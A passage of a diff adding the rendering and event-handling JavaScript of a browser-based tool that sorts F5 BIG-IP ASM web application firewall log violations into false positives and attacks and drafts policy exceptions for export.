+const place = g => [g.at.name ? `${{ param: 'parameter', header: 'header', cookie: 'cookie' }[g.at.in] || g.at.in} ${g.at.name}` : g.at.in === 'url' ? 'the URL' : '', g.what && g.kind === 'viol' ? g.what : '', g.path].filter(Boolean).join('  ·  ');
+const show = (v, m) => { const i = m ? v.indexOf(m) : -1; return i < 0 ? esc(v) : `${esc(v.slice(0, i))}<mark>${esc(m)}</mark>${esc(v.slice(i + m.length))}`; };
+function reqHtml(e, g) { const P = e.params.filter(p => !g.at.name || p.n === g.at.name).slice(0, 4); return `<li><b>${esc(e.method)}</b> ${esc(e.path)} <span class="dim">${esc([e.who, e.geo, e.user && `user ${e.user}`, e.status, e.rating && `rating ${e.rating}`, Number.isNaN(e.at) ? '' : new Date(e.at).toISOString().slice(0, 16).replace('T', ' '), e.id && `support ID ${e.id}`].filter(Boolean).join(', '))}</span>${P.map(p => `<br>${esc(p.n)} = ${show(p.v, g.at.match)}`).join('')}${g.at.in === 'header' ? `<br>User-Agent: ${esc(e.agent)}` : ''}${e.attack.length ? `<br><span style="color:#ffb3bf">${esc(e.attack.join(', '))}</span>` : ''}</li>`; }
+function card(g) {
+  const v = verdict(g), d = g.draft, mine = said.has(g.id), E = [...g.events.filter(e => e.attack.length).slice(0, 4), ...g.events.filter(e => !e.attack.length).slice(0, 6)];
+  return `<li class="${v}" data-g="${g.n}"><div class="hd"><h3>${esc(g.title)}</h3><span class="v">${cnt(g.events.length, 'request')}, ${cnt(g.clients, 'client')}</span>${g.sig ? `<span class="v">${esc(g.sig.id)}</span>` : ''}${g.staged ? '<span class="v">staged, not blocking yet</span>' : ''}${mine ? '<span class="v">your decision</span>' : ''}</div>
+  ${place(g) ? `<div class="at">${esc(place(g))}${g.guess && g.at.name ? ` <span class="dim">(${g.at.in === 'header' ? 'from the signature name' : 'found by looking at the values'})</span>` : ''}</div>` : ''}
+  <ul class="why">${g.why.map(w => `<li class="${w.side}">${esc(w.t)}</li>`).join('')}</ul>
+  ${v === 'attack' ? '' : d.mods ? `<div class="ex"><label class="ck"><input type="checkbox" data-pick="${g.n}"${chosen.has(g.id) ? ' checked' : ''}>Add this exception</label><p>${esc(d.scope)}</p>${g.mixed ? `<p class="warn">It also applies to the ${cnt(g.bad, 'request')} here that ${g.bad === 1 ? 'looks' : 'look'} like an attack.</p>` : ''}${g.guess && g.at.in === 'param' ? '<p class="dim">Check the parameter by one support ID first: this log format does not name it.</p>' : ''}<p class="dim">By hand: ${esc(d.how)}</p></div>` : `<div class="ex"><p>${esc(d.none)}</p></div>`}
+  <details data-open="${g.n}"${opened.has(g.id) ? ' open' : ''}><summary>Requests</summary><ul class="rq">${E.map(e => reqHtml(e, g)).join('')}</ul>${g.events.length > E.length ? `<p class="dim" style="margin-top:6px">${g.events.length - E.length} more.</p>` : ''}</details>
+  <div class="acts">${v !== 'fp' && g.kind !== 'campaign' ? `<button data-say="fp" data-n="${g.n}">It is a false positive</button>` : ''}${v !== 'attack' ? `<button data-say="attack" data-n="${g.n}">It is an attack</button>` : ''}${mine ? `<button data-say="" data-n="${g.n}">Undo</button>` : ''}</div></li>`;
+}
+function groupsHtml() {
+  if (!L) return '<div class="mt"><h2>Sort violations into false positives and attacks</h2><p>Paste log lines from an ASM or Advanced WAF logging profile, or pick the sample.</p></div>';
+  if (!L.events.length) return '<div class="mt"><h2>No ASM log lines found</h2><p>This page reads key-value lines (unit_hostname="…"), ArcSight CEF, and CSV with a header line.<br>Choose "Key-Value Pairs" or "ArcSight" as the format of the logging profile.</p></div>';
+  if (!G.length) return `<div class="mt"><h2>No violations</h2><p>${cnt(L.events.length, 'request')} read, and none of them tripped a check.</p></div>`;
+  const by = k => G.filter(g => verdict(g) === k), n = k => by(k).length, A = by('attack'), T = { fp: ['Likely false positives', 'Many ordinary clients trip the same check in the same place. The exception is drafted: check it, then keep or untick it.'], look: ['Needs your decision', 'The log alone does not settle these. Open the requests and say what they are.'], attack: ['Attacks', 'The policy did its job. No exception is offered.'] };
+  return `<div class="sum"><span class="fp"><b>${n('fp')}</b> likely false positives</span><span class="look"><b>${n('look')}</b> to decide</span><span class="attack"><b>${n('attack')}</b> attacks</span></div>${['fp', 'look', 'attack'].filter(n).map(k => `<h2 class="sec">${T[k][0]}</h2><p class="dim">${T[k][1]}</p><ul class="gs">${(k === 'attack' && !allAttacks ? A.slice(0, 5) : by(k).slice(0, 300)).map(card).join('')}</ul>${k === 'attack' && !allAttacks && A.length > 5 ? `<p style="margin-top:10px"><button data-act="attacks">Show ${A.length - 5} more</button></p>` : ''}`).join('')}`;
+}
+function excsHtml() {
+  if (!G.length) return groupsHtml();
+  const ids = picked(), E = M.effect(L, G, ids), P = M.modifications(G, ids); if (!ids.length) return '<div class="mt"><h2>No exceptions picked</h2><p>Tick "Add this exception" on a group first.</p></div>';
+  return `<div class="box${E.freedBad.length ? ' bad' : ''}"><p style="font-size:15px">With ${cnt(ids.length, 'exception')}, <b>${E.freed}</b> of the ${E.hits} requests with violations trip nothing any more${E.blocked ? `, ${E.freedBlocked} of them blocked today` : ''}.</p><p class="${E.freedBad.length ? 'warn' : 'dim'}">${E.freedBad.length ? `${cnt(E.freedBad.length, 'request')} that ${E.freedBad.length === 1 ? 'looks' : 'look'} like an attack would pass too: ${esc(E.freedBad.slice(0, 3).map(e => `${e.method} ${e.path} from ${e.who}`).join('; '))}.` : 'None of the requests that look like attacks would pass because of them.'}</p></div>
+  <ul class="gs" style="margin-bottom:16px">${G.filter(g => ids.includes(g.id)).map(g => `<li class="${verdict(g)}"><div class="hd"><h3>${esc(g.title)}</h3><span class="sp" style="flex:1"></span><button data-drop="${g.n}">Remove</button></div><p>${esc(g.draft.scope)}</p>${g.draft.wide ? '<p class="dim">This is the narrowest setting BIG-IP has for this check.</p>' : ''}</li>`).join('')}</ul>
+  <div class="box"><h2>How to apply them</h2><ol><li>On the BIG-IP (16.0 or later), export the policy as JSON.</li><li>Put the <code>modifications</code> list below next to <code>policy</code> in that file.</li><li>Import it, replacing the policy. Try it on a copy of the policy first.</li><li>Or make each change by hand: the path is on its card under Groups.</li></ol><p class="dim">New parameters, URLs and file types are written with staging off, so everything else about them stays enforced.</p></div>
+  ${P.map(p => `<h3>${esc(p.policy || 'Policy not named in the log')}</h3><pre tabindex="0">${esc(JSON.stringify({ modifications: p.modifications }, null, 2))}</pre>`).join('')}`;
+}
+function stat() { $('stat').innerHTML = !L ? '<p class="dim">Nothing you load leaves this page.</p>' : `<p>${cnt(L.events.length, 'request')} from ${cnt(L.clients, 'client')}.</p>${L.skipped ? `<p style="color:var(--warn)">${cnt(L.skipped, 'line')} not read: not an ASM line in a format this page knows.</p>` : ''}${L.cut ? '<p style="color:var(--warn)">Only the first 100,000 requests are read.</p>' : ''}${L.proxied ? '<p class="dim">All requests come from one or two addresses, so clients are told apart by X-Forwarded-For.</p>' : ''}<p class="dim">Passwords, tokens and cookies in the requests are left out.</p>`; }
+function render() {
+  for (const b of $('views').children) { const on = b.dataset.v === view; b.setAttribute('aria-selected', on); b.tabIndex = on ? 0 : -1; $(`v_${b.dataset.v}`).hidden = !on; }
+  $('t_excs').textContent = picked().length ? `Exceptions (${picked().length})` : 'Exceptions'; $(view).innerHTML = view === 'groups' ? groupsHtml() : excsHtml(); stat();
+}
+const load = t => { src.value = t; said.clear(); opened.clear(); allAttacks = false; read(); render(); };
+$('samples').innerHTML = WAF_LOG_SAMPLES.map((s, i) => `<button data-sample="${i}"><span>${esc(s.name)}</span><small>${esc(s.note)}</small></button>`).join('');
+$('samples').onclick = e => { const b = e.target.closest('[data-sample]'); if (b) { load(WAF_LOG_SAMPLES[+b.dataset.sample].text); if (innerWidth < 900) PAGE.showCfg(false); } };
+$('clear').onclick = () => { load(''); src.focus(); };
+let deb; src.addEventListener('input', () => { clearTimeout(deb); deb = setTimeout(() => { read(); render(); }, 400); });
+$('views').onclick = e => { const b = e.target.closest('[data-v]'); if (b) { view = b.dataset.v; render(); } };
+$('views').onkeydown = e => { if (!/^Arrow(Left|Right)$/.test(e.key)) return; view = view === 'groups' ? 'excs' : 'groups'; render(); $(`t_${view}`).focus(); };
+const at = n => G.find(g => g.n === +n);
+$('stage').addEventListener('change', e => { const n = e.target.dataset.pick; if (n === undefined) return; const g = at(n); if (e.target.checked) chosen.add(g.id); else chosen.delete(g.id); render(); const el = $('groups').querySelector(`[data-pick="${+n}"]`); if (el) el.focus({ preventScroll: true }); });
+$('stage').addEventListener('toggle', e => { const n = e.target.dataset.open; if (n === undefined) return; const g = at(n); if (g) { if (e.target.open) opened.add(g.id); else opened.delete(g.id); } }, true);
+$('stage').addEventListener('click', e => {
+  const b = e.target.closest('button'); if (!b) return; const d = b.dataset;
+  if (d.act === 'attacks') { allAttacks = true; render(); } else if (d.drop !== undefined) { chosen.delete(at(d.drop).id); render(); }
+  else if (d.say !== undefined) { const g = at(d.n); if (d.say) said.set(g.id, d.say); else said.delete(g.id); if (verdict(g) === 'fp' && g.draft.mods) chosen.add(g.id); else chosen.delete(g.id); render(); const el = $('groups').querySelector(`[data-g="${g.n}"]`); if (el) { el.scrollIntoView({ block: 'nearest' }); const x = el.querySelector('.acts button'); if (x) x.focus({ preventScroll: true }); } toast(`Moved to ${{ fp: 'false positives', look: 'the ones to decide', attack: 'attacks' }[verdict(g)]}.`); }
+});
+async function take(fs) { const f = fs[0]; if (!f) return; if (/\.(ucs|gz|tgz|qkview|zip|tar)$/i.test(f.name)) { toast(`${f.name} is an archive. Extract the log first.`); return; } const t = await f.text(); if (t.slice(0, 4000).includes('\0')) { toast(`${f.name} is not a text file.`); return; } load(t); }
+$('file').onchange = e => { take([...e.target.files]); e.target.value = ''; }; PAGE.onDrop(take);
+$('xJson').onclick = () => { const P = M.modifications(G, picked()); if (!P.length) { PAGE.closeMenu(); toast('No exceptions are picked yet.'); return; } for (const p of P) save(`${(p.policy.replace(/^\/([^/]+\/)*/, '').replace(/[^\w.-]/g, '_') || 'policy')}-modifications.json`, `${JSON.stringify({ modifications: p.modifications }, null, 2)}\n`, 'application/json'); };
+$('xMd').onclick = () => { if (!G.length) { PAGE.closeMenu(); toast('Load a log first.'); return; } const c = s => String(s).replace(/[\\|`*_<>[\]]/g, '\\$&').replace(/\n/g, ' '), ids = picked(), W = { fp: 'False positive', look: 'To decide', attack: 'Attack' }; save('waf-tuning.md', `# WAF tuning\n\n${L.events.length} requests from ${L.clients} clients. Sorted by WAF Tuner from the log alone: check each exception before you apply it.\n\n| Check | Where | Requests | Verdict | Why | Exception |\n|---|---|---|---|---|---|\n${G.map(g => `| ${c(g.title)}${g.sig ? ` (${g.sig.id})` : ''} | ${c(place(g))} | ${g.events.length} | ${W[verdict(g)]}${said.has(g.id) ? ' (decided by hand)' : ''} | ${c(g.why.map(w => w.t).join('. '))} | ${ids.includes(g.id) ? c(g.draft.scope) : 'none'} |`).join('\n')}\n`, 'text/markdown'); };
+BUS.attach({ tool: 'waftune', kind: 'asmlog', input: src, getText: () => src.value, samples: WAF_LOG_SAMPLES.map(s => s.text), accepts: () => false, load });
+load(WAF_LOG_SAMPLES[0].text);
+
+}
+</script>
+</body>
+</html>
